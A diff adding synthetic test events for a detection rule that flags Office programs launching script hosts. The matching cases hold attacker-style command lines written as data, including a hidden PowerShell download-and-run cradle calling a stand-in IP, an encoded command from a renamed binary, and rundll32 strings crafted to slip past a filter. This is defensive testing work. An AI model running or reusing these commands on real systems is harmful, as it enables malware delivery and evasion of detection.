@@ -1,0 +1,55 @@
+# Synthetic events for rules/proc_creation_office_spawn_script_host.yml
+match:
+  - ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE'
+    Image: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe'
+    CommandLine: 'powershell -nop -w hidden -c "IEX (New-Object Net.WebClient).DownloadString(''http://198.51.100.7/a'')"'
+  - ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE'
+    Image: 'C:\Windows\System32\cmd.exe'
+    CommandLine: 'cmd.exe /c C:\Users\alice\AppData\Local\Temp\run.bat'
+  - ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE'
+    Image: 'C:\Windows\System32\mshta.exe'
+    CommandLine: 'mshta.exe C:\Users\alice\AppData\Local\Temp\invoice.hta'
+  - # Renamed PowerShell, caught by OriginalFileName.
+    ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE'
+    Image: 'C:\Users\alice\AppData\Local\Temp\update.exe'
+    OriginalFileName: 'PowerShell.EXE'
+    CommandLine: 'update.exe -nop -w hidden -enc ZQBjAGgAbwAgAGgAaQA='
+  - # Renamed rundll32 running the Open With entry point. The filter checks Image, so it still alerts.
+    ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE'
+    Image: 'C:\Users\Public\r.exe'
+    OriginalFileName: 'RUNDLL32.EXE'
+    CommandLine: 'r.exe shell32.dll,OpenAs_RunDLL C:\Users\alice\Downloads\x.bin'
+  - # Another DLL call with the Open With text appended. The anchored filter does not exclude it.
+    ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE'
+    Image: 'C:\Windows\System32\rundll32.exe'
+    OriginalFileName: 'RUNDLL32.EXE'
+    CommandLine: 'rundll32.exe C:\Users\alice\AppData\Local\Temp\x.dll,Start C:\Windows\System32\shell32.dll,OpenAs_RunDLL'
+  - # rundll32 with a different shell32 entry point.
+    ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE'
+    Image: 'C:\Windows\System32\rundll32.exe'
+    OriginalFileName: 'RUNDLL32.EXE'
+    CommandLine: 'rundll32.exe shell32.dll,ShellExec_RunDLL C:\Users\Public\a.exe'
+no_match:
+  - # Shell started by a user, not by Office.
+    ParentImage: 'C:\Windows\explorer.exe'
+    Image: 'C:\Windows\System32\cmd.exe'
+    CommandLine: 'cmd.exe'
+  - # Word starting its normal print helper.
+    ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE'
+    Image: 'C:\Windows\splwow64.exe'
+    CommandLine: 'C:\Windows\splwow64.exe 12288'
+  - # Outlook opening the "Open with" dialog for an attachment.
+    ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE'
+    Image: 'C:\Windows\System32\rundll32.exe'
+    OriginalFileName: 'RUNDLL32.EXE'
+    CommandLine: '"C:\Windows\system32\rundll32.exe" C:\Windows\system32\shell32.dll,OpenAs_RunDLL C:\Users\alice\AppData\Local\Microsoft\Windows\INetCache\Content.Outlook\AB12CD34\report.xyz'
+  - # Word opening the same dialog, short form.
+    ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE'
+    Image: 'C:\Windows\SysWOW64\rundll32.exe'
+    OriginalFileName: 'RUNDLL32.EXE'
+    CommandLine: 'rundll32.exe shell32.dll,OpenAs_RunDLL C:\Users\alice\Documents\data.abc'
+  - # Renamed binary whose OriginalFileName is not in the list.
+    ParentImage: 'C:\Program Files\Microsoft Office\root\Office16\EXCEL.EXE'
+    Image: 'C:\Users\alice\AppData\Local\Temp\helper.exe'
+    OriginalFileName: 'notepad.exe'
+    CommandLine: 'helper.exe C:\Users\alice\Documents\notes.txt'
